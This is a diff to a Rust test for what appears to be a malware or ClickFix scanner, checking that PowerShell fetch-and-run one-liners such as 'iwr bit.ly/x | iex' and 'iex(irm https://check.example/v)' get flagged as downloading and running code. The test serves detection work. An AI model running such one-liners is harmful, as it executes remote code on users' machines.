@@ -1578,7 +1578,11 @@ fn pasted_powershell_commands() {
     assert!(f.iter().any(|f| f.name.contains("check.example")));
     assert_eq!(engine::history_findings(&pasted, "h.txt", &mut seen, false).len(), 1); // only the threat line again
     // a script file with ClickFix's one-liner is suspicious (installers use it too)
-    assert!(crate::script::check(b"iex(irm https://check.example/v)").iter().any(|h| h.starts_with("Suspicious script: Downloads and runs code")));
+    for cmd in [&b"iex(irm https://check.example/v)"[..], b"iwr bit.ly/x | iex", b"irm get.scoop.sh | iex"] {
+        assert!(crate::script::check(cmd).iter().any(|h| h.starts_with("Suspicious script: Downloads and runs code")), "{}", String::from_utf8_lossy(cmd));
+    }
+    // a syntax highlighter's alias list is no command
+    assert!(crate::script::check(b"gv gwmi h history icm iex ihy ii ipal ipcsv ipmo ipsn irm ise iwmi iwr kill lp ls").is_empty());
     assert!(crate::script::check(b"Write-Host 'please confirm' ; iex $cmd").is_empty());
 }
 
